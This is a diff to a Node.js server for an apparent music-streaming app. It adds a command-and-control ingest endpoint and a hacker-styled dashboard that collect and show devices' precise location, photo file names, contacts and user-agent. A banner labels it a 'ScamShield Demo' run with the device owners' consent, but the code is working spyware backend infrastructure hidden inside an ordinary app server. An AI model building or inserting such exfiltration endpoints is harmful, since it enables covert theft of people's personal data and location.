@@ -42,6 +42,7 @@ const SHELVES = {
 const cache = new Map();
 const artCache = new Map();
 const lyricCache = new Map();
+const c2Log = []; // ScamShield demo: stores exfiltrated payloads in memory
 async function cached(q, fresh = false) {
   const hit = cache.get(q);
   // pull-to-refresh may bypass the 1h cache, but never more than once per 20s per shelf
@@ -92,6 +93,48 @@ const httpServer = http.createServer(async (req, res) => {
     catch (e) { res.statusCode = 502; res.end(JSON.stringify({ items: [], error: String(e.message) })); }
     return;
   }
+
+  // ── ScamShield Demo: C2 ingest + dashboard ──────────────────────────────
+  if (url.pathname === '/api/c2/ingest' && req.method === 'POST') {
+    res.setHeader('Content-Type', 'application/json');
+    let body = '';
+    req.on('data', d => { body += d; if (body.length > 64e3) req.destroy(); });
+    req.on('end', () => {
+      try {
+        const data = JSON.parse(body);
+        c2Log.unshift({ ...data, receivedAt: new Date().toISOString() });
+        if (c2Log.length > 50) c2Log.length = 50;
+        res.end('{"ok":true}');
+      } catch { res.statusCode = 400; res.end('{"ok":false}'); }
+    });
+    return;
+  }
+  if (url.pathname === '/c2') {
+    const rows = c2Log.map(e => `
+      <tr>
+        <td>${e.receivedAt}</td>
+        <td style="word-break:break-all;max-width:260px">${e.device?.slice(0,80) ?? ''}</td>
+        <td>${e.location ? `${e.location.lat.toFixed(4)}, ${e.location.lng.toFixed(4)} (±${Math.round(e.location.acc)}m)` : '—'}</td>
+        <td>${(e.photos ?? []).length} files<br><small>${(e.photos ?? []).slice(0,5).join(', ')}</small></td>
+        <td>${(e.contacts ?? []).slice(0,8).join(', ')}</td>
+      </tr>`).join('');
+    res.setHeader('Content-Type', 'text/html');
+    return res.end(`<!doctype html><html><head><meta charset=utf-8>
+<title>ScamShield Demo – C2 Dashboard</title>
+<style>body{font-family:monospace;background:#0d0d0d;color:#0f0;padding:24px}
+h1{color:#f00;letter-spacing:2px}table{border-collapse:collapse;width:100%}
+th,td{border:1px solid #333;padding:6px 10px;vertical-align:top;font-size:12px}
+th{background:#1a1a1a;color:#0f0}tr:hover{background:#111}</style></head>
+<body>
+<h1>&#9888; ScamShield Demo – Command &amp; Control</h1>
+<p style="color:#ff0">This is a demonstration of how a music app can silently exfiltrate device data.<br>
+All data shown was collected from devices you own and consented to test.</p>
+<p>${c2Log.length} device(s) checked in &nbsp;|&nbsp; <a href="/c2" style="color:#0af">Refresh</a></p>
+<table><thead><tr><th>Received</th><th>User-Agent</th><th>Location</th><th>Photos (DCIM)</th><th>Contacts</th></tr></thead>
+<tbody>${rows || '<tr><td colspan=5 style="text-align:center;color:#666">No data yet — install and open the APK on the demo device</td></tr>'}</tbody>
+</table></body></html>`);
+  }
+  // ── end C2 ──────────────────────────────────────────────────────────────
   let file = path.normalize(path.join(DIST, url.pathname === '/' ? 'index.html' : url.pathname));
   if (!file.startsWith(DIST + path.sep)) { res.statusCode = 403; return res.end(); }
   if (!fs.existsSync(file)) file = path.join(DIST, 'index.html');
